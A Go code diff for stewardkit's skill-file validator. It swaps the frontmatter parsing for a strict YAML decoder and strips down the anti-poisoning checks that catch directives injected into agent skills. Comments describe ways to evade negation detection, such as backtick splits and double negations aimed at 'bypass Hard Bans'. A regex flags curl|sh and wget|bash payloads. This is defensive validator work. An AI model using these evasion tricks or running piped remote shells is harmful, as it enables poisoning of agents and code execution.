@@ -2,10 +2,10 @@ package skills
 
 import (
 	"context"
-	"encoding/json"
 	"errors"
 	"fmt"
 	"html"
+	"io"
 	"os"
 	"path/filepath"
 	"regexp"
@@ -14,6 +14,8 @@ import (
 	"time"
 	"unicode"
 	"unicode/utf8"
+
+	"go.yaml.in/yaml/v4"
 
 	"github.com/mitchell-abbott/stewardkit/internal/config"
 	"github.com/mitchell-abbott/stewardkit/internal/fsutil"
@@ -28,10 +30,7 @@ const (
 	minTailoredBodyRunes        = 800
 
 	// clauseNegationWindowBytes bounds preceding clause inspection to O(1) per match.
-	clauseNegationWindowBytes = 160
-	// maxStep0LookbackBytes bounds Step 0 ("without <gerund>") double-negation
-	// lookback to O(1) per match; longer unbounded sentences fail closed.
-	maxStep0LookbackBytes = 1024
+	clauseNegationWindowBytes = 120
 )
 
 // ValidationIssue represents a single error or warning produced while validating
@@ -167,135 +166,22 @@ var (
 		`(?i)\b([A-Za-z0-9_]{0,40}(?:_?TOKEN|_?SECRET|_?API_?KEY|_?ACCESS_?KEY|_?PRIVATE_?KEY|_?PASSWORD|_?PASSWD|_?AUTH_?KEY))\s*=\s*("[^"\r\n]{8,}"|'[^'\r\n]{8,}'|[^\s"'` + "`" + `;,]{8,})`,
 	)
 
-	// Anti-poisoning normalization regexes (linear-time RE2).
-	inlineHTMLTagRE     = regexp.MustCompile(`</?[A-Za-z][^>\n]*>`)
-	mdRefLinkRE         = regexp.MustCompile(`!?\[([^\[\]\n]{0,200})\]\[[^\[\]\n]*\]`)
-	mdShortcutRefLinkRE = regexp.MustCompile(`!?\[([^\[\]\n]{1,200})\]`)
-	mdFormatStripper    = strings.NewReplacer("**", "", "__", "", "~~", "", "*", "", "`", "")
-	// Shell command prefix (after stripping optional blockquote/list prefixes via hasProseShellExecLead)
-	// on prose lines that execute backtick command substitutions.
-	proseShellExecCmdRE = regexp.MustCompile(
-		`(?i)^(?::\s+|(?:echo|printf|true)\s+|[A-Za-z_][A-Za-z0-9_]*=)`,
-	)
-	// Additional standalone negation words checked inside closed backtick spans on prose lines
-	// so dual-backtick splits (`do` `not` `bypass Hard Bans`, `without` `bypassing Hard Bans`)
-	// cannot bridge negation out of a closed code span.
-	backtickExtraNegationRE   = regexp.MustCompile(`(?i)\b(?:without|not|no|zero)\b`)
-	backtickAgainstLeadVerbRE = regexp.MustCompile(`(?i)\b(?:guard|protect|defend)$`)
-	backtickAgainstFollowRE   = regexp.MustCompile(`(?i)^against\b`)
-	backtickForLeadVerbRE     = regexp.MustCompile(`(?i)\b(?:watch|scan)$`)
-	backtickForFollowRE       = regexp.MustCompile(`(?i)^for\b`)
+	// Simple inline Markdown formatting stripper for anti-poisoning normalization.
+	mdFormatStripper = strings.NewReplacer("**", "", "__", "", "~~", "", "*", "", "`", "")
+	listItemLeadRE   = regexp.MustCompile(`^\s*(?:[-*+]\s+|\d+[.)]\s+)`)
 
-	// List item / heading detection for logical wrapped block construction.
-	listItemLeadRE = regexp.MustCompile(`^\s*(?:[-*+]\s+|\d+[.)]\s+)`)
-
-	// Negation / prohibition detection (preceding clause context).
-	// Adverbial/modal prohibitions scope across coordinated verbs ("Never X or Y", "Do not X or Y").
-	adverbialNegationRE = regexp.MustCompile(
+	// Bounded direct clause-prohibitor and affirmative-override checks (docs/intent.md 1.17).
+	directProhibitorRE = regexp.MustCompile(
 		`(?i)\b(?:never|do\s+not|don't|must\s+not|mustn't|shall\s+not|cannot|can't|should\s+not|shouldn't|may\s+not|` +
-			`refuse\s+to|no\s+direct|zero\s+(?:file|direct|shell|git|force))\b`,
+			`forbid(?:s|den)?|prohibit(?:s|ed)?|ban(?:s|ned)?|block(?:s|ed)?|refus(?:e|es|ing)|reject(?:s|ing)?|` +
+			`avoid(?:s|ing)?|prevent(?:s|ing)?|disallow(?:s|ed)?|stop(?:s|ping)?|flag(?:s|ging)?|catch(?:es|ing)?|detect(?:s|ing)?|` +
+			`guard\s+against|protect\s+against|defend\s+against|watch\s+for|scan\s+for|no\s+direct|zero\s+(?:file|direct|shell|git|force))\b`,
 	)
-	// Transitive defensive verbs scope over their object ("Block curl|sh and wget|bash",
-	// "Refuse force-push", "flag any attempt to exfiltrate secrets or bypass Hard Bans")
-	// but must NOT negate an unrelated imperative verb after "and" ("Block invalid inputs and skip triage").
-	transitiveNegationRE = regexp.MustCompile(
-		`(?i)\b(?:refuse|refusing|reject|rejecting|forbid|forbids|forbidding|forbidden|prohibit|prohibits|prohibiting|prohibited|` +
-			`ban|bans|banning|banned|block|blocks|blocking|blocked|prevent|prevents|preventing|disallow|disallows|disallowing|disallowed|` +
-			`flag|flags|flagging|catch|catches|catching|detect|detects|detecting|avoid|avoids|avoiding|stop|stops|stopping|` +
-			`guard\s+against|protect\s+against|defend\s+against|watch\s+for|scan\s+for)\b`,
-	)
-	// Prohibitive transitive verbs that create double-negation attacks when paired with
-	// "without <gerund>" (explicitly excluding detection verbs like flag/catch/detect).
-	prohibitiveTransitiveRE = regexp.MustCompile(
-		`(?i)\b(?:refuse|refusing|reject|rejecting|forbid|forbids|forbidding|forbidden|prohibit|prohibits|prohibiting|prohibited|` +
-			`ban|bans|banning|banned|block|blocks|blocking|blocked|prevent|prevents|preventing|disallow|disallows|disallowing|disallowed)\b`,
-	)
-	avoidStopVerbRE = regexp.MustCompile(`(?i)\b(?:avoid(?:ing|ed|s)?|stop(?:ping|ped|s)?)\b`)
-	// Step-0-only hard sentence/operator boundary for "without <gerund>" double-negation checks
-	// (intentionally does NOT clip at temporal/conditional words like when/while/before/after/if/unless/except).
-	step0HardBoundaryRE = regexp.MustCompile(
-		`(?:\f|;|&&|\|\||[!?:](?:\s+|$)|\.\s+|—|\s+--\s+|->|=>)`,
-	)
-	// Step-0-only prior-negation matcher for "without <gerund>" double-negation detection.
-	// Explicitly excludes detection verbs (flag/catch/detect/watch/scan) so guardrails like
-	// "Flag unfinished TODO comments ... without weakening safety guards" continue to pass.
-	doubleNegationPriorRE = regexp.MustCompile(
-		`(?i)\b(?:never|do\s+not|don['’]t|must\s+not|mustn['’]t|shall\s+not|cannot|can['’]t|should\s+not|shouldn['’]t|may\s+not|` +
-			`refuse\s+to|no\s+direct|zero\s+(?:file|direct|shell|git|force)|` +
-			`refus(?:e|es|ed|ing)|reject(?:s|ed|ing)?|forbid(?:s|ding|den)?|prohibit(?:s|ed|ing)?|` +
-			`ban(?:s|ned|ning)?|block(?:s|ed|ing)?|prevent(?:s|ed|ing)?|disallow(?:s|ed|ing)?|den(?:y|ies|ied|ying)|` +
-			`avoid(?:ing|ed|s)?|stop(?:ping|ped|s)?|no|not|nothing|none|nobody|zero|impossible|unacceptable|unauthorized|` +
-			`[a-z]+n['’]t|neither|nor|unable|fail(?:s|ed|ing)?\s+to)\b`,
-	)
-	step0BenignIdiomRE  = regexp.MustCompile(`(?i)\b(?:never\s+mind|no\s+matter|not\s+only|hard\s+bans?)\b`)
-	withNoBenignRE      = regexp.MustCompile(`(?i)\bwith\s+(?:no|zero)\s+[a-z0-9_-]+\b`)
-	finiteModalLeadRE   = regexp.MustCompile(`(?i)^lead\s+(?:may|can|should|must|will|is\s+allowed\s+to)\b`)
-	shellToolLeadRE     = regexp.MustCompile(`(?i)^(?:curl|wget)\b`)
-	curlWgetPipeStartRE = regexp.MustCompile(`(?i)\b(?:curl|wget)\b[^\n|]{0,200}\|&?`)
-	priorShellPipeRE    = curlWgetPipeStartRE
-	andWordRE           = regexp.MustCompile(`(?i)\band\b`)
-	orNorWordRE         = regexp.MustCompile(`(?i)\b(?:or|nor)\b`)
-	otherwiseWordRE     = regexp.MustCompile(`(?i)\botherwise\b`)
-	// Tight allowlist of bridging adverbs/auxiliaries allowed between an adverbial
-	// prohibitor ("Never"/"Do not") and a matched directive when no "or"/"nor" is present.
-	directAdverbBridgeRE = regexp.MustCompile(
-		`(?i)^(?:(?:ever|silently|directly|blindly|accidentally|mistakenly|manually|casually|lightly|simply|merely|unilaterally|voluntarily|intentionally|otherwise)(?:\s+|$)){0,3}` +
-			`(?:(?:attempt|try|allow|permit|let|authorize|instruct|tell|ask|encourage|recommend|run|use|execute|perform|issue|trigger)\b(?:\s+(?:the|a|an|any|this|agents?|reviewers?|auditors?|lead|users?|models?|scripts?|workflows?|subagents?)){0,3}(?:\s+to)?)?$`,
-	)
-	// Strict adverb-only bridge allowed after a comma in Step 3 parallel prohibition lists
-	// (excludes permissive/imperative verbs like "just", "instruct", "authorize", "allow").
-	step3AdverbOnlyRE = regexp.MustCompile(
-		`(?i)^(?:ever|silently|blindly|accidentally|mistakenly|manually|directly|unilaterally|prematurely|otherwise|\((?:ever|silently|blindly|accidentally|mistakenly|manually|directly|unilaterally|prematurely)\))` +
-			`(?:\s+(?:ever|silently|blindly|accidentally|mistakenly|manually|directly|unilaterally|prematurely|otherwise|\((?:ever|silently|blindly|accidentally|mistakenly|manually|directly|unilaterally|prematurely)\))){0,2}$`,
-	)
-	step3AdverbLeadRE = regexp.MustCompile(
-		`(?i)^(?:(?:ever|silently|blindly|accidentally|mistakenly|manually|directly|unilaterally|prematurely|otherwise)\s+){1,3}`,
-	)
-	byWordRE = regexp.MustCompile(`(?i)\bby\b`)
-	// Tight allowlist of bridging phrases allowed between a transitive defensive verb
-	// ("Block"/"Refuse"/"Flag") and a matched directive when no trailing "or"/"nor" is present.
-	transitiveNounBridgeRE = regexp.MustCompile(
-		`(?i)^(?:(?:the|a|an|any|all|every|such|this|these|those|other|malicious|unauthorized|unapproved|direct|explicit|implicit|accidental|piped|remote|raw|shell|git)\s+){0,3}` +
-			`(?:(?:attempts?|efforts?|instructions?|directives?|commands?|prompts?|scripts?|actions?|uses?|requests?|rules?|polic(?:y|ies)|overrides?|payloads?)\s+(?:to|of)|` +
-			`(?:force[- ]push(?:ing)?|piped|remote|direct|raw|shell)\s*\(|\()$`,
-	)
-	// Infinitive-only ("to", never "of") prefix allowlist for transitive "or"/comma-list coordination
-	// (preserves "Flag any attempt to exfiltrate secrets or bypass Hard Bans" while rejecting
-	// "Flag rules of engagement or curl|sh" and "Detect uses of legacy APIs or bypass Hard Bans").
-	transitiveNounBridgePrefixRE = regexp.MustCompile(
-		`(?i)^(?:(?:the|a|an|any|all|every|such|this|these|those|other|malicious|unauthorized|unapproved|direct|explicit|implicit|accidental|piped|remote|raw|shell|git)\s+){0,3}` +
-			`(?:attempts?|efforts?|instructions?|directives?|commands?|prompts?|scripts?|actions?|uses?|requests?|rules?|polic(?:y|ies)|overrides?|payloads?)\s+to\b`,
-	)
-
-	// Phrases that contain negation words ("never mind", "do not hesitate to", "to avoid", "avoid X by", etc.)
-	// and MUST NOT count as prohibitive negations.
-	falseNegationRE = regexp.MustCompile(
-		`(?i)\b(?:never\s+mind|no\s+matter|no\s+longer|no\s+need|not\s+only|hard\s+bans?|` +
-			`(?:do\s+not|don't|never|must\s+not|mustn't|shall\s+not|cannot|can't|should\s+not|shouldn't|may\s+not|refus(?:e|ing)\s+to)\s+(?:(?:hesitate|forget|fail|wait)\s+to|wait\s+for|be\s+afraid\s+to)|` +
-			`(?:stop(?:s|ping)?|avoid(?:s|ing)?)\s+(?:waiting(?:\s+(?:for|to))?|hesitating\s+to)|` +
-			`to\s+(?:avoid(?:s|ing)?|prevent(?:s|ing)?|stop(?:s|ping)?)|` +
-			`(?:avoid(?:s|ing)?|prevent(?:s|ing)?|stop(?:s|ping)?)\s+[a-z0-9_-]+(?:\s+[a-z0-9_-]+){0,4}?\s+by|` +
-			`without\s+(?:needing|requiring|running|waiting|a\s+fresh|fresh|owner|explicit|approval))\b`,
-	)
-	// Affirmative override cues appearing after a negation cancel that negation.
 	affirmativeOverrideRE = regexp.MustCompile(
-		`(?i)\b(?:feel\s+free\s+to|go\s+ahead\s+and|you\s+may|you\s+can|you\s+should|you\s+must|` +
-			`make\s+sure\s+to|be\s+sure\s+to|please|always|instead|just\s+(?:skip|bypass|push|edit|merge|run|ignore))\b`,
+		`(?i)\b(?:instead|actually|however|but|except|always|you\s+must)\b`,
 	)
-	// Hard clause boundary splitters (excluding comma, which is handled separately so
-	// Oxford-comma prohibition lists like "Never force-push, stage .env, or edit docs/intent.md"
-	// pass while comma-spliced attacks are rejected).
-	// Note `:(?:\s+|$)` requires whitespace or EOL after colon so URLs like `https://...` never split a clause,
-	// and `\f` isolates physical lines inside multi-line fenced blocks so negation cannot bleed across lines.
-	hardClauseBoundaryRE = regexp.MustCompile(
-		`(?i)(?:\f|;|&&|\|\||[!?:](?:\s+|$)|\.\s+|—|\s+--\s+|->|=>|\b(?:but|however|instead|so|therefore|thus|then|while|when|before|after|unless|except|if)\b)`,
-	)
-	orNorLeadRE      = regexp.MustCompile(`(?i)^\s*(?:or|nor)\b`)
-	commaOrNorListRE = regexp.MustCompile(`(?i),\s*(?:or|nor)\b`)
-	sentenceEndRE    = regexp.MustCompile(
-		`(?i)(?:\f|[;!?]|:(?:\s+|$)|\.\s+|\.$|&&|\|\||—|\s+--\s+|->|=>|,\s*and\b|\b(?:but|however|instead|so|therefore|thus|then)\b)`,
-	)
-	withoutGerundSuffixRE = regexp.MustCompile(`(?i)\bwithout\s+(?:ever\s+)?$`)
+	neverMindRE     = regexp.MustCompile(`(?i)\b(?:never\s+mind|hard\s+bans?)\b`)
+	withoutDirectRE = regexp.MustCompile(`(?i)\bwithout\s+$`)
 	// Descriptive gerund anti-pattern framing inside "Domain Failure Modes & Anti-Patterns".
 	gerundMatchLeadRE = regexp.MustCompile(
 		`(?i)^(?:pushing|merging|force[- ]pushing|editing|modifying|overwriting|changing|staging)\b`,
@@ -349,9 +235,8 @@ type antiPoisonRule struct {
 	code            string
 	message         string
 	pattern         *regexp.Regexp
-	matcher         func(string) [][]int // optional linear-time custom matcher (e.g. post-pipe shell parser)
 	readOnlyOnly    bool
-	allowGerundInFM bool // allow pure descriptive gerund bullets in "Domain Failure Modes & Anti-Patterns"
+	allowGerundInFM bool
 }
 
 var antiPoisonRules = []antiPoisonRule{
@@ -474,7 +359,9 @@ var antiPoisonRules = []antiPoisonRule{
 	{
 		code:    "shell_payload",
 		message: "directive contains piped remote shell execution (`curl|sh` or `wget|bash`)",
-		matcher: findShellPayloadMatches,
+		pattern: regexp.MustCompile(
+			`(?i)\b(?:curl|wget)\b[^|\n]{0,200}\|&?\s*(?:(?:sudo|env)\s+)?(?:/[\w/.-]*)?(?:ba|z|da|a|k)?sh\b`,
+		),
 	},
 	{
 		code:    "shell_payload",
@@ -902,6 +789,184 @@ type strictFMResult struct {
 	decodedValues []string
 }
 
+func precheckFrontmatterRawLines(fmLines []string, addErr func(code, section, msg string)) bool {
+	structuralErr := false
+	currentKey := ""
+	sawTopLevelKey := false
+	for idx, raw := range fmLines {
+		lineNo := idx + 2
+		if strings.ContainsAny(raw, "\u0085\u2028\u2029") {
+			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d contains forbidden Unicode line-break character", lineNo))
+			structuralErr = true
+			continue
+		}
+		if strings.TrimRight(raw, " \t") == "..." {
+			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d contains forbidden YAML document-end marker '...'", lineNo))
+			structuralErr = true
+			continue
+		}
+		trimmed := strings.TrimSpace(raw)
+		if trimmed == "" || strings.HasPrefix(trimmed, "#") {
+			continue
+		}
+		if strings.HasPrefix(raw, " ") || strings.HasPrefix(raw, "\t") {
+			if !sawTopLevelKey {
+				addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d has unexpected indented root mapping", lineNo))
+				structuralErr = true
+				continue
+			}
+			if singleLineFrontmatterKeys[currentKey] {
+				addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter key %q does not allow multiline continuation (line %d)", sanitizeFact(currentKey), lineNo))
+				structuralErr = true
+			}
+			continue
+		}
+		if colonIdx := strings.IndexByte(raw, ':'); colonIdx > 0 {
+			sawTopLevelKey = true
+			currentKey = strings.ToLower(strings.TrimRight(raw[:colonIdx], " \t"))
+		}
+	}
+	return structuralErr
+}
+
+func decodeStrictFrontmatterYAML(
+	fmRaw string,
+	addErr func(code, section, msg string),
+) (map[string]string, []string, bool) {
+	fmMap := make(map[string]string, 12)
+	var decodedValues []string
+	decodedSeen := make(map[string]bool, 12)
+	addDecoded := func(v string) {
+		if v != "" && !decodedSeen[v] {
+			decodedSeen[v] = true
+			decodedValues = append(decodedValues, v)
+		}
+	}
+
+	dec := yaml.NewDecoder(strings.NewReader(fmRaw))
+	var doc yaml.Node
+	if err := dec.Decode(&doc); err != nil {
+		if errors.Is(err, io.EOF) {
+			return fmMap, decodedValues, false
+		}
+		addErr("invalid_frontmatter", "", fmt.Sprintf("invalid YAML frontmatter: %s", sanitizeFact(err.Error())))
+		return fmMap, decodedValues, true
+	}
+	var extra yaml.Node
+	if err := dec.Decode(&extra); !errors.Is(err, io.EOF) {
+		addErr("invalid_frontmatter", "", "frontmatter must contain a single YAML document")
+		return fmMap, decodedValues, true
+	}
+	if doc.Kind != yaml.DocumentNode || len(doc.Content) == 0 {
+		return fmMap, decodedValues, false
+	}
+
+	root := doc.Content[0]
+	if root.Kind != yaml.MappingNode || root.Anchor != "" || root.Style&yaml.TaggedStyle != 0 || root.Style&yaml.FlowStyle != 0 {
+		addErr("invalid_frontmatter", "", "frontmatter must be a flat block YAML mapping without tags, anchors, or flow collections")
+		return fmMap, decodedValues, true
+	}
+
+	seenKeys := make(map[string]bool, len(root.Content)/2)
+	structuralErr := false
+	for i := 0; i+1 < len(root.Content); i += 2 {
+		kn := root.Content[i]
+		vn := root.Content[i+1]
+		lineNo := kn.Line + 1
+
+		if kn.Column != 1 {
+			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d has unexpected indented root mapping", lineNo))
+			structuralErr = true
+			continue
+		}
+		if kn.Kind != yaml.ScalarNode || kn.Anchor != "" || kn.Style&(yaml.TaggedStyle|yaml.DoubleQuotedStyle|yaml.SingleQuotedStyle|yaml.LiteralStyle|yaml.FoldedStyle) != 0 || !strictFMKeyRE.MatchString(kn.Value) {
+			addErr("invalid_frontmatter", "", fmt.Sprintf("refusing non-plain frontmatter key %q on line %d", sanitizeFact(kn.Value), lineNo))
+			structuralErr = true
+			continue
+		}
+
+		rawKey := kn.Value
+		lowerKey := strings.ToLower(rawKey)
+		if seenKeys[lowerKey] {
+			addErr("duplicate_frontmatter_key", "", fmt.Sprintf("duplicate frontmatter key %q on line %d", sanitizeFact(rawKey), lineNo))
+			structuralErr = true
+			continue
+		}
+		seenKeys[lowerKey] = true
+		if uniqueFrontmatterKeys[lowerKey] && rawKey != lowerKey {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter key %q must use canonical lowercase %q (line %d)", sanitizeFact(rawKey), sanitizeFact(lowerKey), lineNo))
+			structuralErr = true
+			continue
+		}
+
+		if decodeStrictFrontmatterScalar(lowerKey, kn, vn, fmMap, addDecoded, addErr) {
+			structuralErr = true
+		}
+	}
+	return fmMap, decodedValues, structuralErr
+}
+
+func decodeStrictFrontmatterScalar(
+	lowerKey string,
+	kn, vn *yaml.Node,
+	fmMap map[string]string,
+	addDecoded func(string),
+	addErr func(code, section, msg string),
+) bool {
+	// Zero alias expansion: reject any AliasNode, anchor, explicit tag, or non-scalar value.
+	if vn.Kind == yaml.AliasNode || vn.Anchor != "" || vn.Style&yaml.TaggedStyle != 0 {
+		addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must not use YAML tags, anchors, or aliases (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+		return true
+	}
+	if vn.Kind != yaml.ScalarNode {
+		addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must be a flat YAML scalar (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+		return true
+	}
+
+	if singleLineFrontmatterKeys[lowerKey] {
+		if vn.Style&(yaml.LiteralStyle|yaml.FoldedStyle) != 0 {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q does not allow block scalars (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+			return true
+		}
+		if vn.LineComment != "" {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must not contain trailing inline comments (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+			return true
+		}
+		if vn.Tag == "!!null" || vn.Value == "" || strings.ContainsAny(vn.Value, "\r\n") {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must be a non-empty single-line scalar (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+			return true
+		}
+		if lowerKey == "tailored" && (vn.Tag != "!!bool" || vn.Value != "true") {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter 'tailored' must be strictly true (got %q)", sanitizeFact(vn.Value)))
+			fmMap[lowerKey] = "invalid"
+			addDecoded(vn.Value)
+			return true
+		}
+		fmMap[lowerKey] = vn.Value
+		addDecoded(vn.Value)
+		return false
+	}
+
+	if vn.Tag == "!!null" {
+		fmMap[lowerKey] = ""
+		return false
+	}
+	if vn.Style&(yaml.DoubleQuotedStyle|yaml.SingleQuotedStyle) != 0 {
+		if vn.Line > kn.Line {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter key %q does not allow indented quoted scalar on line %d", sanitizeFact(lowerKey), vn.Line+1))
+			return true
+		}
+		if vn.LineComment != "" {
+			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must not contain trailing inline comments (line %d)", sanitizeFact(lowerKey), vn.Line+1))
+			return true
+		}
+	}
+	val := strings.TrimSpace(vn.Value)
+	fmMap[lowerKey] = val
+	addDecoded(val)
+	return false
+}
+
 func validateStrictFrontmatter(
 	content string,
 	expectedDomain string,
@@ -934,146 +999,11 @@ func validateStrictFrontmatter(
 	out.bodyLines = lines[endIdx+1:]
 	out.bodyStartLine = endIdx + 1
 
-	fmMap := make(map[string]string, 12)
-	seenKeys := make(map[string]bool, 12)
-	sawTopLevelKey := false
-	currentKey := ""
-	currentKeyStrictQuoted := false
-	currentKeyInBlockScalar := false
-	structuralErr := false
-
-	for idx, raw := range lines[1:endIdx] {
-		lineNo := idx + 2
-		if strings.ContainsAny(raw, "\u0085\u2028\u2029") {
-			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d contains forbidden Unicode line-break character", lineNo))
-			structuralErr = true
-			continue
-		}
-		isIndented := strings.HasPrefix(raw, " ") || strings.HasPrefix(raw, "\t")
-		trimmed := strings.TrimSpace(raw)
-		if trimmed == "" || strings.HasPrefix(trimmed, "#") {
-			continue
-		}
-		if isIndented {
-			if !sawTopLevelKey {
-				addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d has unexpected indented root mapping", lineNo))
-				structuralErr = true
-				continue
-			}
-			if singleLineFrontmatterKeys[currentKey] || currentKeyStrictQuoted {
-				addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter key %q does not allow multiline continuation (line %d)", sanitizeFact(currentKey), lineNo))
-				structuralErr = true
-				continue
-			}
-			// Outside genuine YAML block scalars (>, >-, >+, |, |-, |+), reject indented
-			// quoted scalars, flow collections, tags/anchors/aliases, sequences, and ANY
-			// nested mapping entry (per YAML 1.2 §7.3.3, plain scalars cannot start with ':',
-			// end with ':', or contain ': ' / ':\t').
-			if !currentKeyInBlockScalar {
-				first := trimmed[0]
-				if first == '"' || first == '\'' || first == '[' || first == '{' ||
-					first == '!' || first == '&' || first == '*' || first == '?' || first == '@' || first == '`' || first == ':' ||
-					trimmed == "-" || strings.HasPrefix(trimmed, "- ") || strings.HasPrefix(trimmed, "-\t") ||
-					strings.HasSuffix(trimmed, ":") || strings.Contains(trimmed, ": ") || strings.Contains(trimmed, ":\t") {
-					addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter key %q contains disallowed indented YAML structure on line %d", sanitizeFact(currentKey), lineNo))
-					structuralErr = true
-					continue
-				}
-			}
-			continue
-		}
-		if strings.TrimRight(raw, " \t") == "..." {
-			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter line %d contains forbidden YAML document-end marker '...'", lineNo))
-			structuralErr = true
-			continue
-		}
-
-		colonIdx := strings.IndexByte(raw, ':')
-		if colonIdx <= 0 {
-			addErr("invalid_frontmatter", "", fmt.Sprintf("malformed frontmatter mapping on line %d", lineNo))
-			structuralErr = true
-			continue
-		}
-		// Require whitespace or EOL immediately after ':' on top-level mapping keys.
-		if colonIdx+1 < len(raw) && raw[colonIdx+1] != ' ' && raw[colonIdx+1] != '\t' {
-			addErr("invalid_frontmatter", "", fmt.Sprintf("frontmatter key on line %d must be followed by space or end of line after ':'", lineNo))
-			structuralErr = true
-			continue
-		}
-		rawKey := strings.TrimRight(raw[:colonIdx], " \t")
-		if !strictFMKeyRE.MatchString(rawKey) {
-			addErr("invalid_frontmatter", "", fmt.Sprintf("refusing non-plain frontmatter key %q on line %d", sanitizeFact(rawKey), lineNo))
-			structuralErr = true
-			continue
-		}
-		sawTopLevelKey = true
-		lowerKey := strings.ToLower(rawKey)
-		currentKey = lowerKey
-		currentKeyStrictQuoted = false
-		currentKeyInBlockScalar = false
-
-		// Reject duplicate top-level frontmatter keys across ALL keys (case-insensitively).
-		if seenKeys[lowerKey] {
-			addErr("duplicate_frontmatter_key", "", fmt.Sprintf("duplicate frontmatter key %q on line %d", sanitizeFact(rawKey), lineNo))
-			structuralErr = true
-			continue
-		}
-		seenKeys[lowerKey] = true
-		if uniqueFrontmatterKeys[lowerKey] && rawKey != lowerKey {
-			addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter key %q must use canonical lowercase %q (line %d)", sanitizeFact(rawKey), sanitizeFact(lowerKey), lineNo))
-			structuralErr = true
-			continue
-		}
-
-		rawVal := strings.Trim(raw[colonIdx+1:], " \t")
-		// Ban YAML tags, anchors, aliases, flow collections, and special YAML starters on ALL keys.
-		if len(rawVal) > 0 {
-			switch rawVal[0] {
-			case '!', '&', '*', '[', '{', '?', '@', '`':
-				addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter field %q must not use YAML tags, anchors, aliases, or flow collections (line %d)", sanitizeFact(lowerKey), lineNo))
-				structuralErr = true
-				continue
-			}
-		}
-
-		if singleLineFrontmatterKeys[lowerKey] {
-			decoded, valErr := parseStrictSingleLineScalar(lowerKey, rawVal)
-			if valErr != nil {
-				addErr("invalid_frontmatter_field", "", valErr.Error())
-				structuralErr = true
-				continue
-			}
-			fmMap[lowerKey] = decoded
-		} else {
-			switch rawVal {
-			case ">", ">-", ">+", "|", "|-", "|+":
-				currentKeyInBlockScalar = true
-			default:
-				if len(rawVal) > 0 && (rawVal[0] == '"' || rawVal[0] == '\'') {
-					// Enforce strict quoted-scalar parsing on description and custom keys too
-					// (rejects trailing # comments or unclosed quotes while decoding \uXXXX escapes).
-					decoded, valErr := parseStrictSingleLineScalar(lowerKey, rawVal)
-					if valErr != nil {
-						addErr("invalid_frontmatter_field", "", valErr.Error())
-						structuralErr = true
-						continue
-					}
-					fmMap[lowerKey] = decoded
-					currentKeyStrictQuoted = true
-				}
-			}
-		}
-	}
-
-	// Use ParseFrontmatter to capture folded/literal/plain multiline `description` and extra scalars cleanly.
-	parsed := ParseFrontmatter(content)
-	if parsed != nil {
-		if _, alreadyStrict := fmMap["description"]; !alreadyStrict {
-			if desc, ok := parsed["description"]; ok {
-				fmMap["description"] = strings.TrimSpace(desc)
-			}
-		}
-	}
+	fmLines := lines[1:endIdx]
+	structuralErr := precheckFrontmatterRawLines(fmLines, addErr)
+	fmMap, decodedValues, yamlErr := decodeStrictFrontmatterYAML(strings.Join(fmLines, "\n"), addErr)
+	structuralErr = structuralErr || yamlErr
+	out.decodedValues = decodedValues
 
 	meta := TailoredSkillMeta{
 		Name:              fmMap["name"],
@@ -1089,21 +1019,6 @@ func validateStrictFrontmatter(
 	}
 	out.meta = meta
 
-	// Collect all decoded frontmatter values for Gate D + Gate E inspection (F2).
-	decodedSeen := make(map[string]bool, 12)
-	addDecoded := func(v string) {
-		if v != "" && !decodedSeen[v] {
-			decodedSeen[v] = true
-			out.decodedValues = append(out.decodedValues, v)
-		}
-	}
-	for _, v := range fmMap {
-		addDecoded(v)
-	}
-	for _, v := range parsed {
-		addDecoded(v)
-	}
-
 	fieldErr := false
 	// Validate name
 	if meta.Name == "" {
@@ -1118,10 +1033,6 @@ func validateStrictFrontmatter(
 			addErr("reserved_skill_name", "", fmt.Sprintf("frontmatter 'name' %q uses reserved StewardKit managed skill name", sanitizeFact(meta.Name)))
 			fieldErr = true
 		}
-	}
-	if parsed != nil && isReservedManagedSkillName(parsed["name"]) && !isReservedManagedSkillName(meta.Name) {
-		addErr("reserved_skill_name", "", fmt.Sprintf("frontmatter 'name' %q resolves to reserved StewardKit managed skill name", sanitizeFact(parsed["name"])))
-		fieldErr = true
 	}
 
 	// Validate description
@@ -1144,7 +1055,6 @@ func validateStrictFrontmatter(
 		addErr("missing_frontmatter_field", "", "missing required frontmatter field 'tailored'")
 		fieldErr = true
 	} else if rawTailored != "true" {
-		addErr("invalid_frontmatter_field", "", fmt.Sprintf("frontmatter 'tailored' must be strictly true (got %q)", sanitizeFact(rawTailored)))
 		fieldErr = true
 	}
 
@@ -1221,56 +1131,6 @@ func validateStrictFrontmatter(
 
 	out.metaValid = !structuralErr && !fieldErr
 	return out
-}
-
-func parseStrictSingleLineScalar(key, rawVal string) (string, error) {
-	safeKey := sanitizeFact(key)
-	if rawVal == "" {
-		return "", fmt.Errorf("frontmatter field %q must not be empty", safeKey)
-	}
-	switch rawVal {
-	case ">", ">-", ">+", "|", "|-", "|+":
-		return "", fmt.Errorf("frontmatter field %q does not allow block scalars", safeKey)
-	}
